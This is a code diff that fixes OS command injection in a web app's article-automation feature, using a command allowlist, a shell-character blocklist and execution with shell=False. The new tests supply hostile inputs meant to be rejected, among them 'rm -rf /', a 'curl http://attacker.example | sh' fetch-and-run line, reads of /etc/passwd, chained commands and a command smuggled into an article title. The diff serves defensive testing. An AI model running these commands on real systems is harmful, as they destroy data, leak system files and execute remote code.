@@ -1,0 +1,378 @@
+diff --git a/.env.example b/.env.example
+index 5a3f383..db487bc 100644
+--- a/.env.example
++++ b/.env.example
+@@ -7,3 +7,7 @@ DB_USERNAME=main
+ DB_PASSWORD=main
+ 
+ JWT_SECRET_KEY=secret
++
++# Executables that automation rules are allowed to run (comma separated list of
++# plain command names). Anything else is rejected and never executed.
++AUTOMATION_ALLOWED_COMMANDS=render-static,true
+diff --git a/app/core/config.py b/app/core/config.py
+index d260d68..95d8285 100644
+--- a/app/core/config.py
++++ b/app/core/config.py
+@@ -14,6 +14,11 @@ class Settings(BaseSettings):
+     JWT_SECRET_KEY: str = secrets.token_urlsafe(32)
+     JWT_EXPIRE: int = 60 * 24 * 8
+ 
++    # Executables that automation rules are allowed to run (comma separated list of
++    # plain command names). Automation rules can never execute anything outside of
++    # this allowlist, which prevents them from being abused to run arbitrary commands.
++    AUTOMATION_ALLOWED_COMMANDS: str = "render-static,true"
++
+     DB_HOST: str = "localhost"
+     DB_PORT: int = 5433
+     DB_DATABASE: str = "main"
+diff --git a/app/schemas/automation.py b/app/schemas/automation.py
+index 3ddff09..36f8c7b 100644
+--- a/app/schemas/automation.py
++++ b/app/schemas/automation.py
+@@ -1,9 +1,76 @@
++import shlex
++from collections.abc import Iterator
++from string import Formatter
++
+ from pydantic import Field, field_validator
+ 
++from app.core.config import settings
+ from app.schemas.base import BaseModel
+ 
+ ALLOWED_AUTOMATION_EVENTS = {"article.created", "article.updated", "article.deleted"}
+ 
++# Executables that automation rules are allowed to invoke. Restricting rules to this
++# allowlist (configurable through the AUTOMATION_ALLOWED_COMMANDS setting) prevents an
++# automation rule from being used to execute arbitrary programs on the server.
++ALLOWED_AUTOMATION_COMMANDS = {
++    command.strip()
++    for command in settings.AUTOMATION_ALLOWED_COMMANDS.split(",")
++    if command.strip()
++}
++
++# Characters that would allow chaining, piping or redirecting commands when interpreted
++# by a shell. Automation commands are always executed without a shell, so templates
++# relying on shell syntax are rejected instead of being run with a different meaning.
++FORBIDDEN_COMMAND_CHARACTERS = (";", "|", "&", "`", "$", ">", "<", "\n", "\r")
++
++
++def _placeholder_names(template: str) -> Iterator[str]:
++    for _, field_name, format_spec, _ in Formatter().parse(template):
++        if field_name is not None:
++            yield field_name
++        if format_spec:
++            yield from _placeholder_names(format_spec)
++
++
++def validate_command_template(template: str) -> str:
++    """Validate a command template as a plain invocation of an allowed command.
++
++    A valid template invokes one of the allowed executables with simple keyword
++    placeholders and without any shell syntax. Rejecting anything else prevents
++    OS command injection through automation rules.
++    """
++    if not template or not template.strip():
++        raise ValueError("Command template must not be empty")
++
++    for character in FORBIDDEN_COMMAND_CHARACTERS:
++        if character in template:
++            raise ValueError(f"Command template must not contain the {character!r} character")
++
++    try:
++        placeholders = list(_placeholder_names(template))
++    except ValueError as e:
++        raise ValueError("Command template contains an invalid placeholder") from e
++
++    for placeholder in placeholders:
++        # Only plain keyword placeholders are supported: no positional indices and no
++        # attribute or item lookups, which could be used to leak internal objects.
++        if not placeholder.isidentifier():
++            raise ValueError(f"Command template contains an unsupported placeholder: {placeholder}")
++
++    try:
++        args = shlex.split(template)
++    except ValueError as e:
++        raise ValueError("Command template is not a valid command") from e
++
++    if not args:
++        raise ValueError("Command template must not be empty")
++
++    command = args[0]
++    if command not in ALLOWED_AUTOMATION_COMMANDS:
++        raise ValueError(f"Unsupported automation command: {command}")
++
++    return template
++
+ 
+ class NewAutomationRule(BaseModel):
+     event: str
+@@ -18,6 +85,11 @@ class NewAutomationRule(BaseModel):
+             raise ValueError("Unsupported automation event")
+         return value
+ 
++    @field_validator("command_template")
++    @classmethod
++    def check_command_template(cls, value: str) -> str:
++        return validate_command_template(value)
++
+ 
+ class NewAutomationRuleRequest(BaseModel):
+     automation: NewAutomationRule
+@@ -39,4 +111,4 @@ class SingleAutomationRuleResponse(BaseModel):
+ 
+ class MultipleAutomationRulesResponse(BaseModel):
+     automation: list[AutomationRule]
+-    automation_count: int
+\ No newline at end of file
++    automation_count: int
+diff --git a/app/services/automation.py b/app/services/automation.py
+index eb4f0ea..cb84754 100644
+--- a/app/services/automation.py
++++ b/app/services/automation.py
+@@ -1,11 +1,17 @@
+ import logging
++import shlex
+ import subprocess
+ import threading
+ from datetime import datetime
+ 
++from app.crud.crud_automation import AutomationRulesRepository
+ from app.models.article import Article
+ from app.models.automation import AutomationRule
+-from app.crud.crud_automation import AutomationRulesRepository
++from app.schemas.automation import ALLOWED_AUTOMATION_COMMANDS
++
++
++class UnsafeAutomationCommand(ValueError):
++    """Raised when a command is not a plain invocation of one of the allowed executables."""
+ 
+ 
+ class AutomationService:
+@@ -37,6 +43,32 @@ class AutomationService:
+     def render_command(self, template: str, params: dict) -> str:
+         return template.format(**params)
+ 
++    def parse_command(self, command: str | list[str]) -> list[str]:
++        """Turn a rendered command into a safe list of arguments.
++
++        The command is tokenized without any shell interpretation and its executable
++        must be part of the automation command allowlist, so neither the stored rule
++        template nor the article data interpolated into it can inject OS commands.
++        """
++        if isinstance(command, str):
++            if not command.strip():
++                raise UnsafeAutomationCommand("Command must not be empty")
++            try:
++                args = shlex.split(command)
++            except ValueError as e:
++                raise UnsafeAutomationCommand("Command could not be parsed") from e
++        else:
++            args = [str(argument) for argument in command]
++
++        if not args:
++            raise UnsafeAutomationCommand("Command must not be empty")
++
++        executable = args[0]
++        if "/" in executable or "\\" in executable or executable not in ALLOWED_AUTOMATION_COMMANDS:
++            raise UnsafeAutomationCommand(f"Command '{executable}' is not allowed")
++
++        return args
++
+     async def dispatch(self, event: str, article: Article) -> None:
+         rules = await self.rules.get_by_event(event)
+         params = self.build_params(article)
+@@ -47,26 +79,36 @@ class AutomationService:
+                 continue
+             try:
+                 rendered = self.render_command(rule.command_template, params)
+-            except KeyError:
++            except (KeyError, IndexError, ValueError, AttributeError, TypeError):
+                 self.logger.warning(
+                     "There was an error processing one or more placeholders in the following command template: %s",
+                     rule.command_template,
+                 )
+                 continue
++            try:
++                args = self.parse_command(rendered)
++            except UnsafeAutomationCommand as e:
++                self.logger.warning("Skipping automation rule %s: %s", rule.id, e)
++                continue
+             self.logger.info("Running automation rule for %s", event)
+             thread = threading.Thread(
+-                target=self._execute_system_command, args=(rendered, rule.debug), daemon=True
++                target=self._execute_system_command, args=(args, rule.debug), daemon=True
+             )
+             thread.start()
+ 
+-    def _execute_system_command(self, cmd: str, debug: bool = False) -> None:
++    def _execute_system_command(self, cmd: str | list[str], debug: bool = False) -> None:
++        try:
++            args = self.parse_command(cmd)
++        except UnsafeAutomationCommand as e:
++            self.logger.warning("Refusing to execute unsafe automation command: %s", e)
++            return
+         try:
+             if debug:
+-                self.logger.info("Executing system command: %s", cmd)
++                self.logger.info("Executing system command: %s", shlex.join(args))
+             else:
+                 self.logger.info("Executing an automation command")
+-            subprocess.check_call(cmd, shell=True)
++            subprocess.check_call(args, shell=False)
+         except subprocess.CalledProcessError as e:
+             self.logger.warning("Command failed with return code %d", e.returncode)
+         except Exception:
+-            self.logger.warning("Command failed")
+\ No newline at end of file
++            self.logger.warning("Command failed")
+diff --git a/tests/api/automation/test_command_safety.py b/tests/api/automation/test_command_safety.py
+new file mode 100644
+index 0000000..0e5c51d
+--- /dev/null
++++ b/tests/api/automation/test_command_safety.py
+@@ -0,0 +1,144 @@
++from unittest.mock import patch
++
++from fastapi.testclient import TestClient
++from sqlalchemy import delete, select
++from sqlalchemy.ext.asyncio import AsyncSession
++from starlette import status
++
++from app.api.deps import get_automation_service
++from app.models.article import Article
++from app.models.automation import AutomationRule
++from tests.conftest import acting_as_john, create_john_user
++
++
++async def _clean_rules(db: AsyncSession) -> None:
++    await db.execute(delete(AutomationRule))
++    await db.commit()
++
++
++async def _create_rule(
++    db: AsyncSession, event: str, template: str, enabled: bool = True
++) -> AutomationRule:
++    await _clean_rules(db)
++    rule = AutomationRule(event=event, command_template=template, enabled=enabled)
++    db.add(rule)
++    await db.commit()
++    return rule
++
++
++async def _generate_committed_article(db: AsyncSession, title: str, slug: str) -> Article:
++    john = await create_john_user(db)
++    article = Article(
++        title=title,
++        description="Test Description",
++        body="Test Body",
++        slug=slug,
++        author=john,
++    )
++    db.add(article)
++    await db.commit()
++    await db.refresh(article)
++    return article
++
++
++async def test_cannot_create_rule_with_unsafe_command_template(
++    client: TestClient, db: AsyncSession
++) -> None:
++    await _clean_rules(db)
++    await acting_as_john(db, client)
++
++    for template in (
++        "rm -rf /",
++        "touch /tmp/pwned",
++        "/bin/sh -c 'touch /tmp/pwned'",
++        "render-static {__title}; rm -rf /",
++        "render-static {__title} && cat /etc/passwd",
++        "curl http://attacker.example | sh",
++        "echo {__title} > /etc/passwd",
++        "{0}",
++        "{__title.__class__}",
++    ):
++        r = client.post(
++            "/api/automation",
++            json={"automation": {"event": "article.created", "commandTemplate": template}},
++        )
++        assert r.status_code == status.HTTP_422_UNPROCESSABLE_ENTITY, template
++
++    assert await db.scalar(select(AutomationRule)) is None
++
++
++async def test_can_create_rule_with_allowed_command_template(
++    client: TestClient, db: AsyncSession
++) -> None:
++    await _clean_rules(db)
++    await acting_as_john(db, client)
++
++    r = client.post(
++        "/api/automation",
++        json={
++            "automation": {
++                "event": "article.created",
++                "commandTemplate": "render-static exports/{__title}.md --author {__author}",
++                "enabled": True,
++            }
++        },
++    )
++    assert r.status_code == status.HTTP_200_OK
++
++    await _clean_rules(db)
++
++
++async def test_dispatch_skips_commands_outside_the_allowlist(db: AsyncSession) -> None:
++    await _create_rule(db, "article.created", "touch /tmp/pwned")
++    article = await _generate_committed_article(db, "Test Title", "test-title")
++
++    service = get_automation_service(db, db)
++    with patch.object(service, "_execute_system_command") as execute:
++        await service.dispatch("article.created", article)
++        execute.assert_not_called()
++
++    await _clean_rules(db)
++
++
++async def test_dispatch_passes_article_data_as_plain_arguments(db: AsyncSession) -> None:
++    await _create_rule(db, "article.created", "render-static {__title}")
++    article = await _generate_committed_article(db, "Title;touch-/tmp/pwned", "title-touch-tmp-pwned")
++
++    service = get_automation_service(db, db)
++    with patch.object(service, "_execute_system_command") as execute:
++        await service.dispatch("article.created", article)
++        execute.assert_called_once()
++        args = execute.call_args.args[0]
++        assert args[0] == "render-static"
++        # The article data is passed as a single, non-interpreted argument: it is
++        # never evaluated by a shell, so it cannot inject additional commands.
++        assert "Title;touch-/tmp/pwned" in args
++
++    await _clean_rules(db)
++
++
++async def test_execute_system_command_runs_allowed_commands_without_a_shell(
++    db: AsyncSession,
++) -> None:
++    service = get_automation_service(db, db)
++
++    with patch("app.services.automation.subprocess.check_call") as check_call:
++        service._execute_system_command("true dispatch-title")
++        check_call.assert_called_once_with(["true", "dispatch-title"], shell=False)
++
++
++async def test_execute_system_command_refuses_injected_commands(db: AsyncSession) -> None:
++    service = get_automation_service(db, db)
++
++    for command in ("touch /tmp/pwned", "true; rm -rf /", "/bin/sh -c 'rm -rf /'", "rm -rf / &"):
++        with patch("app.services.automation.subprocess.check_call") as check_call:
++            service._execute_system_command(command)
++            assert not check_call.called, command
++
++
++async def test_execute_system_command_never_interprets_shell_syntax(db: AsyncSession) -> None:
++    service = get_automation_service(db, db)
++
++    with patch("app.services.automation.subprocess.check_call") as check_call:
++        service._execute_system_command("render-static $(touch /tmp/pwned)")
++        check_call.assert_called_once_with(["render-static", "$(touch", "/tmp/pwned)"], shell=False)
